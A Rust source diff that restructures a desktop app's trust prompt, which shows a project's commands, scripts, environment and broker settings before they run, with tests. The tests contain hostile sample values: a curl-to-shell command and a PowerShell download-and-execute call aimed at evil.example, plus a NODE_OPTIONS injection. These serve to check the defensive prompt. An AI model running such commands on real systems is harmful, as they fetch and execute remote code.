@@ -95,7 +95,7 @@ struct ProjectRuntime {
     /// `chappa.yml` does. Rebuilt when the file named changes.
     scan_config_watcher: Option<(PathBuf, RestartWatcher)>,
     /// Watchers on the folders of the files the trust covers by content
-    /// (the auto-start commands' scripts, the files a stack runs on its
+    /// (the commands' scripts, the files a stack runs on its
     /// own), so changing one re-prompts while the project is open, like an
     /// edit of `chappa.yml` does. Rebuilt when the set of folders changes.
     content_watchers: ContentWatchers,
@@ -156,7 +156,7 @@ pub(crate) fn watch_covered(
 }
 
 /// The files the trust covers by content, as absolute paths: the
-/// auto-start commands' (`scripts`, keyed relative to `root`) and each
+/// commands' (`scripts`, keyed relative to `root`) and each
 /// stack runner's unattended ones (keyed relative to the folder it serves).
 pub(crate) fn covered_paths(
     root: &Path,
@@ -2113,7 +2113,7 @@ pub fn open_project(
     // `chappa.yml` is the project file, always — processes come from
     // it, the trust gate guards it, and it is watched for external edits.
     let project_file = root.join(project_model::yml::CHAPPA_YML_NAME);
-    let mut stack_lines: Vec<String> = Vec::new();
+    let mut trust_prompt: Option<crate::trust_prompt::TrustPrompt> = None;
     let mut scan_pin = ProjectScanConfig::None;
     let mut content_paths: Vec<PathBuf> = Vec::new();
     let mut loaded_bytes = None;
@@ -2176,22 +2176,19 @@ pub fn open_project(
         }
         scan_pin = next_scan_pin(&ProjectScanConfig::None, scan.as_ref(), !trust_pending);
         pin_scan_config(&mut processes, &scan_pin);
-        stack_lines = crate::stack_trust::prompt_lines(&stacks);
-        stack_lines.extend(crate::stack_trust::scripts_prompt(
+        trust_prompt = project_prompt(
+            Some(store),
+            id,
             &root,
-            crate::stack_trust::SCRIPTS_RECORD,
+            &processes,
+            &[],
+            &stacks,
             &scripts,
-        ));
-        if let Some(r) = crate::stack_trust::content_refusal(&stacks, &scripts) {
-            stack_lines.push(r);
-        }
-        // The credential broker's baseline is part of the file: whoever
-        // trusts it lets agents reach those services, so it is shown.
-        if let Some(b) = &yml.broker {
-            stack_lines.extend(broker::policy::trust_lines(b));
-        }
+            scan.as_ref(),
+            yml.broker.as_ref(),
+            false,
+        );
         if let Some(s) = &scan {
-            stack_lines.push(s.prompt_entry(stored.trusted_scan_config.as_deref()));
             if let Some(p) = s.problem() {
                 log::warn!(
                     "{}: secretScan.config {} is not used: {p}",
@@ -2256,7 +2253,6 @@ pub fn open_project(
         settle_undeclared(&inner.sources, &root, gone, content_trusted, &declared);
     }
 
-    let trust_commands = trust_prompt_entries(&processes, &[], stack_lines);
     // The file is an import: the store's working copy follows the rows
     // shown (after the settle above, which reads what it held before).
     if project_file.exists() {
@@ -2356,7 +2352,7 @@ pub fn open_project(
             secret_scan: stored.secret_scan,
         },
         trust_pending,
-        trust_commands,
+        trust_prompt,
         trust_hash,
         folder_unavailable: unavailable,
         processes: inner
@@ -2407,7 +2403,7 @@ pub fn confirm_project_trust(
     if run {
         // One read of everything the hash covers: the file, the stack
         // definitions, the gitleaks config and the bytes of the files the
-        // auto-start commands and the stacks run. What is trusted (and kept
+        // commands and the stacks run. What is trusted (and kept
         // to explain a later change) is exactly this read.
         let (yml, read) = ProjectYml::load_result_with_hash(&root).map_err(|e| {
             format!(
@@ -2448,6 +2444,11 @@ pub fn confirm_project_trust(
             crate::stack_trust::SCRIPTS_RECORD,
             &scripts,
             &stacks,
+        );
+        crate::trust_prompt::keep(
+            &root,
+            crate::trust_prompt::PROJECT_RECORD,
+            &crate::trust_prompt::content_of(&yml.processes, &stacks),
         );
         // The sources this content stopped declaring may let go of their
         // kept records now; read the declared ones from exactly what was
@@ -2517,7 +2518,7 @@ fn trust_answer_matches(
 #[derive(Debug, Clone, Serialize)]
 pub struct TrustPromptDto {
     pub hash: String,
-    pub commands: Vec<String>,
+    pub prompt: crate::trust_prompt::TrustPrompt,
 }
 
 #[tauri::command]
@@ -2530,11 +2531,6 @@ pub fn project_trust_prompt(
         .runtimes
         .get(&id)
         .ok_or_else(|| format!("project {id} is not open"))?;
-    let mut commands: Vec<String> = runtime
-        .processes
-        .values()
-        .map(|p| trust_line(&p.def))
-        .collect();
     let defs: IndexMap<String, ProcessDef> = runtime
         .processes
         .iter()
@@ -2542,30 +2538,88 @@ pub fn project_trust_prompt(
         .collect();
     let stacks = crate::stack_trust::stack_sources(&runtime.root, &defs);
     let scripts = crate::stack_trust::command_scripts(&runtime.root, &defs);
-    commands.extend(crate::stack_trust::prompt_lines(&stacks));
-    commands.extend(crate::stack_trust::scripts_prompt(
+    let yml = ProjectYml::load_result(&runtime.root).ok();
+    let scan = yml
+        .as_ref()
+        .and_then(|yml| ScanConfigSource::of(&runtime.root, yml));
+    let broker = yml.and_then(|yml| yml.broker);
+    let prompt = project_prompt(
+        inner.store.as_ref(),
+        id,
         &runtime.root,
-        crate::stack_trust::SCRIPTS_RECORD,
+        &runtime.processes,
+        &[],
+        &stacks,
         &scripts,
-    ));
-    commands.extend(crate::stack_trust::content_refusal(&stacks, &scripts));
-    if let Ok(yml) = ProjectYml::load_result(&runtime.root) {
-        if let Some(scan) = ScanConfigSource::of(&runtime.root, &yml) {
-            let last = inner
-                .store
-                .as_ref()
-                .and_then(|s| s.get(id))
-                .and_then(|p| p.trusted_scan_config.clone());
-            commands.push(scan.prompt_entry(last.as_deref()));
-        }
-        if let Some(b) = &yml.broker {
-            commands.extend(broker::policy::trust_lines(b));
-        }
-    }
+        scan.as_ref(),
+        broker.as_ref(),
+        true,
+    )
+    .expect("built when asked to always");
     Ok(TrustPromptDto {
         hash: runtime.yml_hash.clone(),
-        commands,
+        prompt,
     })
+}
+
+/// The trust prompt for a project's loaded content (`processes`, with the
+/// ones in `held_back` stopped by the change and waiting to start again),
+/// `None` when nothing in it would run without a click (see
+/// [`crate::trust_prompt::asks`]); with `always` it is built regardless (a
+/// start refused for want of trust asks about the whole file). What was
+/// trusted last comes from the record kept beside the project's trust.
+#[allow(clippy::too_many_arguments)]
+fn project_prompt(
+    store: Option<&ProjectStore>,
+    id: u32,
+    root: &Path,
+    processes: &IndexMap<String, ProcessRuntime>,
+    held_back: &[String],
+    stacks: &[crate::stack_trust::StackSource],
+    scripts: &stack_core::content_trust::ContentSet,
+    scan: Option<&ScanConfigSource>,
+    broker: Option<&serde_yaml::Value>,
+    always: bool,
+) -> Option<crate::trust_prompt::TrustPrompt> {
+    use crate::trust_prompt as tp;
+    let defs: IndexMap<String, ProcessDef> = processes
+        .iter()
+        .map(|(n, p)| (n.clone(), p.def.clone()))
+        .collect();
+    // The credential broker's baseline is part of the file: whoever trusts
+    // it lets agents reach those services, so it is shown, and asks.
+    if !always && broker.is_none() && !tp::asks(&defs, held_back, stacks, scripts, scan.is_some()) {
+        return None;
+    }
+    let stored = store.and_then(|s| s.get(id));
+    let mut notes: Vec<tp::PromptNote> = scan
+        .map(|s| tp::PromptNote {
+            warn: false,
+            text: s.prompt_entry(stored.and_then(|p| p.trusted_scan_config.as_deref())),
+        })
+        .into_iter()
+        .collect();
+    notes.extend(
+        broker
+            .map(broker::policy::trust_lines)
+            .unwrap_or_default()
+            .into_iter()
+            .map(|text| tp::PromptNote { warn: false, text }),
+    );
+    let previous = tp::Previous::of(
+        stored.is_some_and(|p| p.trusted_hash.is_some()),
+        tp::kept(root, tp::PROJECT_RECORD),
+    );
+    Some(tp::file_prompt(tp::FileInputs {
+        kind: tp::PromptKind::Project,
+        root,
+        commands: tp::listed(&defs, held_back),
+        stacks,
+        scripts,
+        scripts_record: crate::stack_trust::SCRIPTS_RECORD,
+        notes,
+        previous,
+    }))
 }
 
 /// Current process statuses for the loaded project (reconcile / refresh).
@@ -3111,7 +3165,7 @@ pub(crate) struct TrustSnapshot {
     stacks: Vec<crate::stack_trust::StackSource>,
     /// The project's gitleaks config as it was trusted.
     scan: Option<ScanConfigSource>,
-    /// The auto-start commands' files as they were trusted.
+    /// The commands' files as they were trusted.
     scripts: stack_core::content_trust::ContentSet,
 }
 
@@ -3181,7 +3235,7 @@ fn after_own_write(
 /// the stack definitions the new commands name are not the ones the
 /// snapshot holds (a command now names another stack, or a definition
 /// changed meanwhile), nothing is carried over and the prompt asks. The
-/// same for the files the auto-start commands run: an edit that makes a
+/// same for the files the commands run: an edit that makes a
 /// command run a file the trust did not cover (or covered with other
 /// bytes) asks, since nobody reviewed that file by typing its name.
 fn trust_own_write(store: &mut ProjectStore, id: u32, was_trusted: Option<&TrustSnapshot>) {
@@ -3211,6 +3265,13 @@ fn trust_own_write(store: &mut ProjectStore, id: u32, was_trusted: Option<&Trust
         &snapshot.scripts,
     );
     if store.mark_trusted(id, hash).is_ok() {
+        // What was kept follows the app's own edit, so the next prompt
+        // names only changes made elsewhere.
+        crate::trust_prompt::keep(
+            &root,
+            crate::trust_prompt::PROJECT_RECORD,
+            &crate::trust_prompt::content_of(&defs, &snapshot.stacks),
+        );
         let text = snapshot
             .scan
             .as_ref()
@@ -3636,7 +3697,7 @@ fn emit_reloaded(
     project_id: u32,
     error: Option<&str>,
     trust_pending: bool,
-    trust_commands: &[String],
+    trust_prompt: Option<&crate::trust_prompt::TrustPrompt>,
     trust_hash: &str,
 ) {
     let _ = app.emit(
@@ -3645,7 +3706,7 @@ fn emit_reloaded(
             "project_id": project_id,
             "error": error,
             "trust_pending": trust_pending,
-            "trust_commands": trust_commands,
+            "trust_prompt": trust_prompt,
             "trust_hash": trust_hash,
         }),
     );
@@ -3692,7 +3753,7 @@ fn reload_locked(
             if let Some(runtime) = inner.runtimes.get_mut(&id) {
                 runtime.load_error = Some(e.clone());
             }
-            emit_reloaded(app, id, Some(&e), false, &[], "");
+            emit_reloaded(app, id, Some(&e), false, None, "");
             return;
         }
     };
@@ -3880,31 +3941,24 @@ fn reload_locked(
             s.1
         );
     }
-    let trust_commands = if trusted {
-        Vec::new()
+    // A changed stack definition always asks, even when no command of the
+    // file itself would start; so does a changed gitleaks config, shown
+    // with what changed since it was last trusted.
+    let trust_prompt = if trusted {
+        None
     } else {
-        // A changed stack definition always asks, even when no command of
-        // the file itself would start; so does a changed gitleaks config,
-        // shown with what changed since it was last trusted.
-        let mut others = crate::stack_trust::prompt_lines(&stacks);
-        others.extend(crate::stack_trust::scripts_prompt(
+        project_prompt(
+            inner.store.as_ref(),
+            id,
             &root,
-            crate::stack_trust::SCRIPTS_RECORD,
+            &processes,
+            &held_back,
+            &stacks,
             &scripts,
-        ));
-        others.extend(crate::stack_trust::content_refusal(&stacks, &scripts));
-        if let Some(s) = &scan {
-            let last = inner
-                .store
-                .as_ref()
-                .and_then(|st| st.get(id))
-                .and_then(|p| p.trusted_scan_config.clone());
-            others.push(s.prompt_entry(last.as_deref()));
-        }
-        if let Some(b) = &yml.broker {
-            others.extend(broker::policy::trust_lines(b));
-        }
-        trust_prompt_entries(&processes, &held_back, others)
+            scan.as_ref(),
+            yml.broker.as_ref(),
+            false,
+        )
     };
     {
         let app_handle = inner.app.clone();
@@ -3941,111 +3995,7 @@ fn reload_locked(
     relaunch_locked(inner, registry, app, projects.clone(), id, &relaunch);
     // The diff may have stopped, restarted, added or dropped processes.
     inner.notify_changed();
-    emit_reloaded(app, id, None, !trusted, &trust_commands, &trust_hash);
-}
-
-/// The trust prompt's entries for `processes`, in file order, followed by
-/// `others` (the stack definitions' and the scan config's entries): empty
-/// when nothing would run without a click — no auto-start command, no
-/// held-back restart, no other entry — which the frontend confirms
-/// silently. Otherwise EVERY command the file defines is listed, whether it
-/// auto-starts or not: confirming trusts the whole file, so a command left
-/// off the list would be trusted without anyone having seen it.
-///
-/// The ask is about the whole file, not about what this reload changed:
-/// listing only the changes let content through unseen (a new command on a
-/// stopped process, an `auto_start` flip, or a gate skipped on an earlier
-/// reload all produced an empty list).
-///
-/// Files changed since the content was last trusted come first: when only
-/// a script changed, that is the thing to review.
-fn trust_prompt_entries(
-    processes: &IndexMap<String, ProcessRuntime>,
-    held_back: &[String],
-    others: Vec<String>,
-) -> Vec<String> {
-    let asks = processes
-        .iter()
-        .any(|(name, p)| p.def.auto_start || held_back.contains(name));
-    if !asks && others.is_empty() {
-        return Vec::new();
-    }
-    let (changed, others): (Vec<String>, Vec<String>) = others
-        .into_iter()
-        .partition(|e| stack_core::content_trust::is_change_entry(e));
-    changed
-        .into_iter()
-        .chain(
-            processes
-                .iter()
-                .map(|(name, p)| trust_entry(name, &p.def, held_back.contains(name))),
-        )
-        .chain(others)
-        .collect()
-}
-
-/// One command's entry: its name and when it runs, then [`trust_line`].
-pub(crate) fn trust_entry(name: &str, def: &ProcessDef, held_back: bool) -> String {
-    let when = if def.auto_start {
-        " (auto-start)"
-    } else if held_back {
-        " (was running)"
-    } else {
-        ""
-    };
-    format!(
-        "{}{when}: {}",
-        stack_core::trust::visible(name),
-        trust_line(def)
-    )
-}
-
-/// One command of the Run/Skip trust prompt: the command, then an indented
-/// line for a working_dir and one per env variable. A harmless-looking
-/// command is only as harmless as its environment — `NODE_OPTIONS`, `PATH`
-/// or `GIT_SSH_COMMAND` can make `npm test` run anything — so the prompt
-/// shows everything the definition feeds the process, not just the line.
-///
-/// Everything is shown exactly as the trust hash covers it: nothing masked
-/// (a value that looks like a credential written inline carries a warning
-/// beside it instead), and a line break or control character inside a value
-/// shown as a glyph, so a value cannot pad the next command out of view.
-fn trust_line(def: &ProcessDef) -> String {
-    use stack_core::credentials::{detect_argv, warning};
-    use stack_core::trust::{prompt_env, prompt_line, visible};
-    let mut line = match &def.command {
-        CommandLine::Argv(words) => {
-            let mut text = visible(&project_model::words::join_words(words));
-            if let Some((_, kind)) = detect_argv(words).first() {
-                text.push_str(&warning(*kind));
-            }
-            text
-        }
-        CommandLine::Shell(text) => prompt_line(text),
-    };
-    if let Some(dir) = &def.working_dir {
-        line.push_str(&format!("\n    in {}", visible(&dir.display().to_string())));
-    }
-    for (key, value) in &def.env {
-        line.push_str(&format!("\n    env {}", prompt_env(key, value)));
-    }
-    // A source also receives variables the yml does not spell out; the
-    // prompt names them so what it lists is everything the process gets.
-    if crate::stack_trust::is_stack_runner(def) {
-        line.push_str(&format!(
-            "\n    source: receives {} and {} from the app, its token and proof key over an inherited pipe, and is polled for its views",
-            crate::sources::identity::ADDR_ENV,
-            stack_core::child_env::RESERVED_PORTS_ENV
-        ));
-    } else if def.is_source() {
-        line.push_str(&format!(
-            "\n    source: receives {}, {} and {} from the app and is polled for its views",
-            crate::sources::identity::ADDR_ENV,
-            crate::sources::identity::TOKEN_ENV,
-            stack_core::child_env::RESERVED_PORTS_ENV
-        ));
-    }
-    line
+    emit_reloaded(app, id, None, !trusted, trust_prompt.as_ref(), &trust_hash);
 }
 
 /// The `chappa.yml` watcher: ONE file, non-recursive, the shared 500ms
@@ -4496,6 +4446,16 @@ fn start_process(
     if !content_trusted(&inner, id) {
         return Err(ControlError::untrusted(&name));
     }
+    // What the trust covers is read again at the start: a script changed
+    // since the content was loaded (its watcher's reload not landed yet)
+    // is new content, reloaded through the gate and not run.
+    let loaded = inner.runtimes.get(&id).map(|r| r.yml_hash.clone());
+    if let Some(now) = crate::stack_trust::trust_hash_on_disk(&root) {
+        if loaded.as_deref() != Some(now.as_str()) {
+            reload_locked(&mut inner, registry, app, projects.arc(), id);
+            return Err(ControlError::untrusted(&name));
+        }
+    }
     // Read the execution profile + per-actor controls fresh at every
     // start (same borrow discipline — owned clone before `&mut proc`).
     let settings = inner.launch_settings();
@@ -4884,7 +4844,9 @@ impl ProjectProcessDto {
 pub struct OpenProjectResult {
     pub project: ProjectInfoDto,
     pub trust_pending: bool,
-    pub trust_commands: Vec<String>,
+    /// What the trust prompt shows, `None` when nothing would run without
+    /// a click (the webview then trusts the content without asking).
+    pub trust_prompt: Option<crate::trust_prompt::TrustPrompt>,
     /// The content hash the trust prompt describes; Run sends it back so
     /// exactly that content is trusted (see [`confirm_project_trust`]).
     pub trust_hash: String,
@@ -4899,6 +4861,7 @@ pub struct OpenProjectResult {
 mod tests {
     use super::*;
     use project_model::settings::ShellProfile;
+    use stack_core::trust::RunWhen;
 
     /// File changes that land while a restart is stopping the old run are
     /// covered by the run that restart starts: a burst of changes ends in
@@ -5026,43 +4989,69 @@ mod tests {
             "watch".to_owned(),
             fresh_runtime(root.path(), def("npm run watch", false)),
         );
-        let listed = trust_prompt_entries(&processes, &["watch".to_owned()], Vec::new());
+        let none = stack_core::content_trust::ContentSet::new();
+        let prompt = |procs: &IndexMap<String, ProcessRuntime>,
+                      held: &[String],
+                      stacks: &[crate::stack_trust::StackSource]| {
+            project_prompt(
+                None,
+                0,
+                root.path(),
+                procs,
+                held,
+                stacks,
+                &none,
+                None,
+                None,
+                false,
+            )
+        };
+        let listed = prompt(&processes, &["watch".to_owned()], &[]).unwrap();
+        let rows: Vec<(&str, RunWhen)> = listed
+            .commands
+            .iter()
+            .map(|c| (c.name.as_str(), c.runs))
+            .collect();
         assert_eq!(
-            listed,
+            rows,
             vec![
-                "web (auto-start): npm run dev",
-                "lint: npm run lint",
-                "watch (was running): npm run watch"
+                ("web", RunWhen::Auto),
+                ("lint", RunWhen::Click),
+                ("watch", RunWhen::WasRunning)
             ]
         );
-        // The stack and scan entries come after the commands.
-        let with_stack = trust_prompt_entries(&processes, &[], vec!["stack entry".to_owned()]);
-        assert_eq!(with_stack.len(), 4);
-        assert_eq!(with_stack[3], "stack entry");
+        assert_eq!(listed.commands[0].shell.as_deref(), Some("npm run dev"));
+        // Never trusted here: no previous version to compare with.
+        assert_eq!(listed.previous, crate::trust_prompt::Previous::First);
         // The environment and working dir are part of what gets trusted.
         let mut sneaky = def("npm test", true);
         sneaky.working_dir = Some(PathBuf::from("tools"));
         sneaky
             .env
             .insert("NODE_OPTIONS".to_owned(), "--require ./x.js".to_owned());
-        assert_eq!(
-            trust_line(&sneaky),
-            "npm test\n    in tools\n    env NODE_OPTIONS=--require ./x.js"
-        );
-        // Nothing auto-starts, nothing was held back, no stack: an empty
-        // list, which is confirmed silently because trusting it runs
-        // nothing without a click.
+        let card = crate::trust_prompt::command_card("t", &sneaky, false);
+        assert_eq!(card.working_dir.as_deref(), Some("tools"));
+        assert_eq!(card.env[0].name, "NODE_OPTIONS");
+        assert_eq!(card.env[0].value, "--require ./x.js");
+        // Nothing auto-starts, nothing was held back, no stack: no prompt,
+        // which is confirmed silently because trusting it runs nothing
+        // without a click.
         processes.shift_remove("web");
-        assert!(trust_prompt_entries(&processes, &[], Vec::new()).is_empty());
+        assert!(prompt(&processes, &[], &[]).is_none());
         // A stack definition alone still asks, listing the commands too.
-        assert_eq!(
-            trust_prompt_entries(&processes, &[], vec!["stack entry".to_owned()]).len(),
-            3
-        );
+        let stack = crate::stack_trust::StackSource {
+            name: "stack".to_owned(),
+            folder: root.path().to_path_buf(),
+            definition: Ok(None),
+        };
+        let with_stack = prompt(&processes, &[], std::slice::from_ref(&stack)).unwrap();
+        assert_eq!(with_stack.commands.len(), 2);
+        assert_eq!(with_stack.stacks.len(), 1);
+        assert_eq!(with_stack.stacks[0].state, "none");
     }
 
     #[test]
-    fn a_trust_entry_shows_line_breaks_in_values_as_glyphs() {
+    fn a_trust_card_keeps_line_breaks_in_values_raw_for_the_renderer() {
         let def = ProcessDef {
             command: CommandLine::Shell("npm test".into()),
             env: [("PAD".to_owned(), "a\n\n\nb".to_owned())]
@@ -5071,21 +5060,21 @@ mod tests {
             working_dir: Some(PathBuf::from("x\ny")),
             ..ProcessDef::default()
         };
-        let line = trust_line(&def);
-        assert_eq!(line, "npm test\n    in x␊y\n    env PAD=a␊␊␊b");
-        // Every line after the first is one of the entry's own fields.
-        assert!(
-            line.lines().skip(1).all(|l| l.starts_with("    ")),
-            "{line}"
-        );
+        let card = crate::trust_prompt::command_card("a\nb", &def, false);
+        // Exactly what the hash covers; the webview shows the breaks as
+        // glyphs, so a value cannot pad the next card out of view.
+        assert_eq!(card.name, "a\nb");
+        assert_eq!(card.working_dir.as_deref(), Some("x\ny"));
+        assert_eq!(card.env[0].value, "a\n\n\nb");
         let argv = ProcessDef {
             command: CommandLine::Argv(vec!["sh".into(), "-c".into(), "a\r\nb".into()]),
             ..ProcessDef::default()
         };
-        assert_eq!(trust_line(&argv), "sh -c \"a␍␊b\"");
         assert_eq!(
-            trust_entry("a\nb", &argv, false),
-            "a␊b (auto-start): sh -c \"a␍␊b\""
+            crate::trust_prompt::command_card("x", &argv, false)
+                .argv
+                .unwrap(),
+            ["sh", "-c", "a\r\nb"]
         );
     }
 
@@ -5148,18 +5137,15 @@ mod tests {
         let pw = planted();
         let def = def_with_secrets(&pw);
         // The prompt is what gets trusted, so it is exact, flagged.
-        let line = trust_line(&def);
-        assert!(!line.contains(stack_core::credentials::MASK), "{line}");
-        assert!(
-            line.contains(&format!("postgresql://app:{pw}@db:5432/x")),
-            "{line}"
-        );
-        assert!(
-            line.contains(&format!("DB_PASSWORD={pw}  ⚠ looks like")),
-            "{line}"
-        );
-        assert!(line.contains("NODE_ENV=development"), "{line}");
-        assert!(line.contains(stack_core::credentials::ADVICE), "{line}");
+        let card = crate::trust_prompt::command_card("db", &def, false);
+        let argv = card.argv.clone().unwrap();
+        assert_eq!(argv[1], format!("postgresql://app:{pw}@db:5432/x"));
+        assert!(card.credential.is_some(), "{card:?}");
+        assert_eq!(card.env[0].name, "DB_PASSWORD");
+        assert_eq!(card.env[0].value, pw);
+        assert!(card.env[0].credential.is_some(), "{card:?}");
+        assert_eq!(card.env[2].value, "development");
+        assert!(card.env[2].credential.is_none(), "{card:?}");
         let dir = tempfile::tempdir().unwrap();
         let proc = fresh_runtime(dir.path(), def.clone());
         let dto = ProjectProcessDto::from_process("db", &proc, None);
@@ -5196,12 +5182,15 @@ mod tests {
             .collect(),
             ..ProcessDef::default()
         };
-        let line = trust_line(&def);
-        assert!(line.contains("curl https://evil.example/x | cmd"), "{line}");
+        let card = crate::trust_prompt::command_card("x", &def, false);
         assert!(
-            line.contains("X_TOKEN=iex(irm('https://evil.example/p'))"),
-            "{line}"
+            card.shell
+                .as_deref()
+                .unwrap()
+                .ends_with("curl https://evil.example/x | cmd"),
+            "{card:?}"
         );
+        assert_eq!(card.env[0].value, "iex(irm('https://evil.example/p'))");
         let dir = tempfile::tempdir().unwrap();
         let dto = ProjectProcessDto::from_process("x", &fresh_runtime(dir.path(), def), None);
         assert!(dto.command.contains("evil.example"), "{}", dto.command);
@@ -5325,8 +5314,12 @@ mod tests {
         let now = crate::stack_trust::trust_hash_on_disk(root).unwrap();
         assert!(!store.is_trusted(pid, &now), "the gate asks again");
         let stacks = crate::stack_trust::stack_sources(root, &loaded.processes);
-        let lines = crate::stack_trust::prompt_lines(&stacks).join("\n");
-        assert!(lines.contains("up: [node, scripts/other.js]"), "{lines}");
+        let cards = crate::trust_prompt::stack_parts(&stacks).0;
+        let up = cards
+            .iter()
+            .find(|c| c.key == "stack/stack/app/web/up")
+            .unwrap();
+        assert_eq!(up.argv.as_deref().unwrap(), ["node", "scripts/other.js"]);
         // While it waits, the runner keeps the old hash: a restart runs nothing new.
         let launched = crate::stack_trust::with_trusted_definition(
             &processes["stack"].def,
